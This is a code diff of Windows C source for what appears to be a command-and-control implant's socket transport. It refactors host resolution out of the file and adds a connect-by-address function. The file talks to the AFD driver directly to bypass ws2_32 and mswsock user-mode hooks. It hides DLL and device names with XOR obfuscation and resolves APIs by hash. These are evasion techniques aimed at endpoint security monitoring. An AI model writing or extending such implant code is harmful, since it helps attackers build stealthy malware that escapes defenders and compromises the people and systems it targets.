@@ -3,9 +3,8 @@
  *
  * Socket operations use NtDeviceIoControlFile against the AFD driver and
  * endpoint creation uses NtCreateFile, so the transport bypasses ws2_32 and
- * mswsock user-mode hooks. Host names are resolved through dnsapi's DNS Client
- * API and numeric addresses through the native IPv4/IPv6 parsers; neither path
- * calls ws2_32 socket APIs.
+ * mswsock user-mode hooks. Callers pass resolved addresses; host name
+ * resolution is the resolver module's concern.
  */
 
 #define WIN32_LEAN_AND_MEAN
@@ -16,6 +15,7 @@
 #include "api_hash.h"
 #include "ndll.h"
 #include "obf.h"
+#include "platform.h"
 
 #include <stdatomic.h>
 #include <stddef.h>
@@ -58,9 +58,6 @@ static const uint8_t afd_path_xor[] = {
 static const uint8_t afd_name_xor[] = {0x1b, 0x3c, 0x3e, 0x15, 0x2a, 0x3f,
                                        0x34, 0x0a, 0x3b, 0x39, 0x31, 0x3f,
                                        0x2e, 0x02, 0x02, 0x5a};
-
-static const uint8_t dnsapi_name_xor[] = {0x3e, 0x34, 0x29, 0x3b, 0x2a,
-                                          0x33, 0x74, 0x3e, 0x36, 0x36};
 
 typedef struct {
   uint32_t next_entry_offset;
@@ -130,31 +127,6 @@ typedef struct {
   c2_afd_io_status_word status;
   uintptr_t information;
 } c2_afd_io_status_block;
-
-/* DNS_RECORDA has a fixed pointer-width prefix before the record union. */
-typedef struct c2_afd_dns_record {
-  struct c2_afd_dns_record *next;
-  char *name;
-  uint16_t type;
-  uint16_t data_length;
-  uint32_t flags;
-  uint32_t ttl;
-  uint32_t reserved;
-  union {
-    uint32_t ipv4;
-    uint8_t ipv6[16];
-  } data;
-} c2_afd_dns_record;
-
-_Static_assert(offsetof(c2_afd_dns_record, data) ==
-                   (sizeof(void *) == 8 ? 32u : 24u),
-               "DNS_RECORD layout mismatch");
-
-typedef LONG(WINAPI *c2_dns_query_a_fn)(PCSTR, WORD, DWORD, PVOID,
-                                        c2_afd_dns_record **, PVOID *);
-typedef void(WINAPI *c2_dns_free_fn)(PVOID, int);
-typedef LONG(NTAPI *c2_rtl_ipv4_fn)(PCSTR, BOOLEAN, LPSTR *, struct in_addr *);
-typedef LONG(NTAPI *c2_rtl_ipv6_fn)(PCSTR, struct in6_addr *, PULONG, PUSHORT);
 
 typedef struct {
   HANDLE handle;
@@ -405,152 +377,13 @@ static size_t afd_add_ipv6(c2_afd_target *out, size_t count, size_t max,
   return count + 1;
 }
 
-static size_t afd_numeric_targets(const char *host, uint16_t port,
-                                  c2_afd_target *out, size_t max) {
-  void *ntdll = c2_win_module_find_hash(C2_HASH_MOD_NTDLL);
-  if (ntdll == NULL)
-    return 0;
-  c2_rtl_ipv4_fn parse4 = (c2_rtl_ipv4_fn)c2_win_module_symbol_hash(
-      ntdll, C2_HASH_RTLIPV4STRINGTOADDRESSA, 0);
-  if (parse4 != NULL) {
-    struct in_addr addr;
-    LPSTR end = NULL;
-    if (parse4(host, TRUE, &end, &addr) == 0 && end != NULL && *end == '\0') {
-      uint8_t bytes[4];
-      memcpy(bytes, &addr, 4);
-      return afd_add_ipv4(out, 0, max, port, bytes);
-    }
-  }
-  c2_rtl_ipv6_fn parse6 = (c2_rtl_ipv6_fn)c2_win_module_symbol_hash(
-      ntdll, C2_HASH_RTLIPV6STRINGTOADDRESSEXA, 0);
-  if (parse6 != NULL) {
-    struct in6_addr addr;
-    ULONG scope = 0;
-    USHORT port_unused = 0;
-    memset(&addr, 0, sizeof(addr));
-    if (parse6(host, &addr, &scope, &port_unused) == 0) {
-      uint8_t bytes[16];
-      memcpy(bytes, &addr, 16);
-      return afd_add_ipv6(out, 0, max, port, bytes, (uint32_t)scope);
-    }
-  }
-  return 0;
-}
-
-static int afd_dns_ready(c2_dns_query_a_fn *query, c2_dns_free_fn *dfree) {
-  static c2_dns_query_a_fn g_query;
-  static c2_dns_free_fn g_free;
-  static atomic_int g_state;
-  static atomic_flag g_lock = ATOMIC_FLAG_INIT;
-  int state = atomic_load_explicit(&g_state, memory_order_acquire);
-  if (state == 2) {
-    *query = g_query;
-    *dfree = g_free;
-    return 0;
-  }
-  if (state < 0)
+static int afd_connect_targets(const c2_afd_target *targets,
+                               size_t target_count, uint32_t timeout_ms) {
+  if (targets == NULL || target_count == 0)
     return -1;
-  while (atomic_flag_test_and_set_explicit(&g_lock, memory_order_acquire))
-    ;
-  state = atomic_load_explicit(&g_state, memory_order_relaxed);
-  if (state == 0) {
-    void *module = c2_win_module_load_xor(C2_HASH_MOD_DNSAPI, dnsapi_name_xor,
-                                          sizeof(dnsapi_name_xor), 0x5a);
-    if (module != NULL) {
-      g_query = (c2_dns_query_a_fn)c2_win_module_symbol_hash(
-          module, C2_HASH_DNSQUERYA, 0);
-      g_free =
-          (c2_dns_free_fn)c2_win_module_symbol_hash(module, C2_HASH_DNSFREE, 0);
-    }
-    if (g_query == NULL || g_free == NULL) {
-      g_query = NULL;
-      g_free = NULL;
-      state = -1;
-    } else {
-      state = 2;
-    }
-    atomic_store_explicit(&g_state, state, memory_order_release);
-  }
-  atomic_flag_clear_explicit(&g_lock, memory_order_release);
-  if (state != 2)
-    return -1;
-  *query = g_query;
-  *dfree = g_free;
-  return 0;
-}
-
-static size_t afd_dns_targets(const char *host, uint16_t port,
-                              c2_afd_target *out, size_t max) {
-  c2_dns_query_a_fn query = NULL;
-  c2_dns_free_fn dfree = NULL;
-  if (afd_dns_ready(&query, &dfree) != 0)
-    return 0;
-  size_t count = 0;
-  c2_afd_dns_record *records = NULL;
-  if (query(host, 1, 0, NULL, &records, NULL) == 0) {
-    for (c2_afd_dns_record *r = records; r != NULL && count < max;
-         r = r->next) {
-      if (r->type == 1 && r->data_length == 4) {
-        uint8_t bytes[4];
-        memcpy(bytes, &r->data.ipv4, 4);
-        count = afd_add_ipv4(out, count, max, port, bytes);
-      }
-    }
-  }
-  if (records != NULL)
-    dfree(records, 1);
-
-  if (count < max) {
-    records = NULL;
-    if (query(host, 28, 0, NULL, &records, NULL) == 0) {
-      for (c2_afd_dns_record *r = records; r != NULL && count < max;
-           r = r->next) {
-        if (r->type == 28 && r->data_length == 16)
-          count = afd_add_ipv6(out, count, max, port, r->data.ipv6, 0);
-      }
-    }
-    if (records != NULL)
-      dfree(records, 1);
-  }
-  return count;
-}
-
-static size_t afd_resolve(const char *host, uint16_t port, c2_afd_target *out,
-                          size_t max) {
-  if (host == NULL || host[0] == '\0' || out == NULL || max == 0)
-    return 0;
-  if (strcmp(host, "localhost") == 0) {
-    static const uint8_t loopback[4] = {127, 0, 0, 1};
-    return afd_add_ipv4(out, 0, max, port, loopback);
-  }
-  size_t count = afd_numeric_targets(host, port, out, max);
-  if (count > 0)
-    return count;
-  return afd_dns_targets(host, port, out, max);
-}
-
-int c2_win_afd_connect(const char *host, const char *port,
-                       uint32_t timeout_ms) {
-  if (host == NULL || port == NULL || c2_win_api_init() != 0)
-    return -1;
-  uint16_t port_number = 0;
-  if (afd_parse_port(port, &port_number) != 0)
-    return -1;
-  if (timeout_ms == 0)
-    timeout_ms = 30000u;
-  else if (timeout_ms == INFINITE || timeout_ms > 0x7fffffffu)
-    timeout_ms = 0x7fffffffu;
-
-  c2_afd_target targets[C2_AFD_MAX_ADDRS];
-  size_t target_count =
-      afd_resolve(host, port_number, targets, C2_AFD_MAX_ADDRS);
-  if (target_count == 0)
-    return -1;
-
   int slot = afd_reserve_slot();
   if (slot < 0)
     return -1;
-
   for (size_t i = 0; i < target_count; i++) {
     int family = targets[i].storage.ss_family;
     HANDLE handle = NULL;
@@ -562,6 +395,7 @@ int c2_win_afd_connect(const char *host, const char *port,
       continue;
     }
     c2_afd_socket sock;
+    memset(&sock, 0, sizeof(sock));
     sock.handle = handle;
     sock.event = event;
     sock.timeout_ms = timeout_ms;
@@ -594,6 +428,60 @@ int c2_win_afd_connect(const char *host, const char *port,
   }
   afd_release_reserved(slot);
   return -1;
+}
+
+int c2_win_afd_connect_addr(uint8_t family, const uint8_t *addr,
+                            uint32_t scope_id, uint16_t port,
+                            uint32_t timeout_ms) {
+  if (addr == NULL || port == 0)
+    return -1;
+  if (timeout_ms == 0)
+    timeout_ms = 30000u;
+  else if (timeout_ms == INFINITE || timeout_ms > 0x7fffffffu)
+    timeout_ms = 0x7fffffffu;
+  c2_afd_target target;
+  memset(&target, 0, sizeof(target));
+  if (family == C2_HOST_FAMILY_V4) {
+    struct sockaddr_in *sin = (struct sockaddr_in *)&target.storage;
+    sin->sin_family = AF_INET;
+    sin->sin_port = afd_htons(port);
+    memcpy(&sin->sin_addr, addr, 4);
+    target.length = (int)sizeof(*sin);
+  } else if (family == C2_HOST_FAMILY_V6) {
+    struct sockaddr_in6 *sin6 = (struct sockaddr_in6 *)&target.storage;
+    sin6->sin6_family = AF_INET6;
+    sin6->sin6_port = afd_htons(port);
+    memcpy(&sin6->sin6_addr, addr, 16);
+    sin6->sin6_scope_id = scope_id;
+    target.length = (int)sizeof(*sin6);
+  } else {
+    return -1;
+  }
+  return afd_connect_targets(&target, 1, timeout_ms);
+}
+
+int c2_win_afd_connect(const char *host, const char *port,
+                       uint32_t timeout_ms) {
+  if (host == NULL || port == NULL || c2_win_api_init() != 0)
+    return -1;
+  uint16_t port_number = 0;
+  if (afd_parse_port(port, &port_number) != 0)
+    return -1;
+  c2_host_addr addrs[C2_AFD_MAX_ADDRS];
+  size_t count = 0;
+  if (c2_platform_resolve_host(host, addrs, C2_AFD_MAX_ADDRS, &count) != 0)
+    return -1;
+  c2_afd_target targets[C2_AFD_MAX_ADDRS];
+  size_t n = 0;
+  for (size_t i = 0; i < count && n < C2_AFD_MAX_ADDRS; i++) {
+    if (addrs[i].family == C2_HOST_FAMILY_V4)
+      n = afd_add_ipv4(targets, n, C2_AFD_MAX_ADDRS, port_number,
+                       addrs[i].addr);
+    else if (addrs[i].family == C2_HOST_FAMILY_V6)
+      n = afd_add_ipv6(targets, n, C2_AFD_MAX_ADDRS, port_number, addrs[i].addr,
+                       addrs[i].scope_id);
+  }
+  return afd_connect_targets(targets, n, timeout_ms);
 }
 
 int c2_win_afd_send(int slot, const uint8_t *buf, size_t len) {
